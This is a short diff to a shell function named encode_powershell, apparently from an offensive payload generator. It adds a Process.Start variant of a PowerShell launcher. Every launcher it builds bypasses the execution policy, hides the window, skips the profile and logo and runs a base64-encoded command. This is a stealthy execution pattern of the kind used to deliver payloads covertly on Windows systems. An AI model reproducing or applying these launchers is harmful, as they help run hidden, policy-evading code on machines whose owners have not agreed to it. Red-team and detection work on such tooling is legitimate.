@@ -175,6 +175,8 @@ encode_powershell() {
         powershell_cmd="Start-Process powershell -ArgumentList '-ep bypass -w hidden -nop -nol -noni -ec $encoded_string' -WindowStyle Hidden"
     elif [[ ! -z $encoding_type ]] && [[ $encoding_type == *"background.cmd"* ]] && [[ $encoding_type != *"short"* ]]; then
         powershell_cmd="start /b powershell -ep bypass -w hidden -nop -nol -noni -ec $encoded_string"
+    elif [[ ! -z $encoding_type ]] && [[ $encoding_type == *"process.start"* ]]; then
+        powershell_cmd="Process.Start(\"powershell\", \"-ep bypass -w hidden -nop -nol -noni -ec $encoded_string\")"
     else
         powershell_cmd="powershell -ep bypass -w hidden -nop -nol -noni -ec $encoded_string"
     fi
